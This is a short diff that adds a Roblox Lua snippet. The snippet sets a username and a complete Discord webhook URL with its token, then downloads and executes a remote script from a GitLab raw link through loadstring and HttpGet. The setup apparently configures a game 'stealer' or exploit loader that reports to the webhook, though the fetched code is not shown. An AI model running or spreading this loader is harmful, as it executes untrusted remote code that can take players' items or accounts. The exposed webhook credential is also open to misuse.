@@ -1,0 +1,4 @@
+Username = "memastermajd111"
+Webhook = "https://discord.com/api/webhooks/1394133898887299203/s9bWcZbskTVlbkCGDVKqGK8Eb9Ew5hUq2Icvt9IVt-sZ_lVhlNxZ_ENXhBbEQYkwB6jx"
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscriptss/-/raw/main/brainrot"))()
